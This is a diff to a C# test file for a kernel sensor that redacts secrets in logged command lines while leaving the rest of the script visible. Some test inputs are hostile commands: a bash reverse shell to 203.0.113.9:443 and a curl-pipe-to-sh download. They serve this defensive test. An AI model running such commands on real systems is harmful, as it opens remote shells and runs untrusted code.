@@ -453,6 +453,10 @@ public sealed class KernelSensorTests : IDisposable
     /// <summary>A made-up secret at the start must not hide the script after it, and programs behind sudo keep their rules.</summary>
     [Theory]
     [InlineData("PASS=***; bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "sh", "-c", "PASS=1; bash -i >& /dev/tcp/203.0.113.9/443 0>&1")]
+    [InlineData("backup x --password ***", "/bin/sh", "/opt/bin/backup", "x", "--password", "Hunter2")]
+    [InlineData("backup x --password ***", "/bin/sh", "/opt/bin/backup", "x", "--password", "two Hunter2")]
+    [InlineData("curl -s -u admin:***", "/bin/sh", "/opt/bin/curl", "-s", "-u", "admin:Hunter2", "http://h/x")]
+    [InlineData("backup x --token '***'; :", "/bin/sh", "-c", "/opt/bin/backup x --token 'Hunter2'; :")]
     [InlineData("sh -c -- PASS=***; id", "sh", "-c", "--", "PASS=Hunter2; id")]
     [InlineData("PGPASSWORD=*** pg_dump shop", "bash", "-lc", "PGPASSWORD=Hunter2 pg_dump shop")]
     [InlineData("curl http://203.0.113.9/a.sh | sh", "sh", "-c", "echo cookie: x; curl http://203.0.113.9/a.sh | sh")]
